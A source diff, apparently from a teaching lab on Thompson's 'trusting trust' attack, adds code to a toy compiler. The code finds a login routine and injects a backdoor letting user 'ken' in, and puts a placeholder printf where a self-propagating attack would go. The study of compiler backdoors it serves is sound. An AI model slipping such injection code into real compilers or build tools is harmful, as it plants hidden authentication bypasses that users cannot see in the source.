@@ -14,11 +14,8 @@
 // a not very interesting compile: throw the input into a 
 // temporary file and then call gcc on the result.
 static void compile(char *program, char *outname) {
-    FILE *fp = fopen("./temp-out.c", "w");
+     FILE *fp = fopen("./temp-out.c", "w");
     assert(fp);
-    fprintf(fp, "%s", program);
-    fclose(fp);
-
 
     /*****************************************************************
      * Step 1:
@@ -30,24 +27,41 @@ static void compile(char *program, char *outname) {
     // and inject an attack for "ken":
     static char login_attack[] = "if(strcmp(user, \"ken\") == 0) return 1;";
 
-     
-
     /*****************************************************************
-     * Step 2:
+     * Step 2: (needed for compile signature check)
      */
-
     // search for the start of the compile routine: 
     static char compile_sig[] =
             "static void compile(char *program, char *outname) {\n"
             "    FILE *fp = fopen(\"./temp-out.c\", \"w\");\n"
             "    assert(fp);"
             ;
-
-    // and inject a placeholder "attack":
-    // inject this after the assert above after the call to fopen.
-    // not much of an attack.   this is just a quick placeholder.
     static char compile_attack[] 
               = "printf(\"%s: could have run your attack here!!\\n\", __FUNCTION__);";
+
+    char *login_pos = strstr(program, login_sig);
+    char *compile_pos = strstr(program, compile_sig);
+
+    if (login_pos != NULL) {
+        // inject login attack
+        char *after_sig = login_pos + strlen(login_sig);
+        int prefix_len = after_sig - program;
+        fwrite(program, 1, prefix_len, fp);
+        fprintf(fp, "\n    %s\n", login_attack);
+        fprintf(fp, "%s", after_sig);
+    } else if (compile_pos != NULL) {
+        // inject compile attack
+        char *after_sig = compile_pos + strlen(compile_sig);
+        int prefix_len = after_sig - program;
+        fwrite(program, 1, prefix_len, fp);
+        fprintf(fp, "\n    %s\n", compile_attack);
+        fprintf(fp, "%s", after_sig);
+    } else {
+        // No signature found, write as is 
+        fprintf(fp, "%s", program);
+    }
+
+    fclose(fp);
 
 
 
